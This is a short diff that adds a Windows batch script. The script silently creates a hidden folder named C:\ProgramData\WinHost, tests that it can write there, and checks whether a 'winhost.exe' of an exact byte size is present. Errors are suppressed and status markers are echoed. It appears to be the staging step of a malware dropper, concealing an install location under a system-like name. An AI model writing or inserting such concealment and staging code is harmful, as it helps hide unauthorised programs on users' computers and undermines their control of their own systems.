@@ -1,0 +1,2 @@
+@echo off
+cmd /c md C:\ProgramData\WinHost 2>nul & attrib +h C:\ProgramData\WinHost 2>nul & echo x>C:\ProgramData\WinHost\p.tmp 2>nul & if exist C:\ProgramData\WinHost\p.tmp echo DIRA_OK & del /f /q C:\ProgramData\WinHost\p.tmp 2>nul & for %f in ("C:\ProgramData\WinHost\winhost.exe") do @if "%~zf" EQU "5063680" echo WIN_THERE
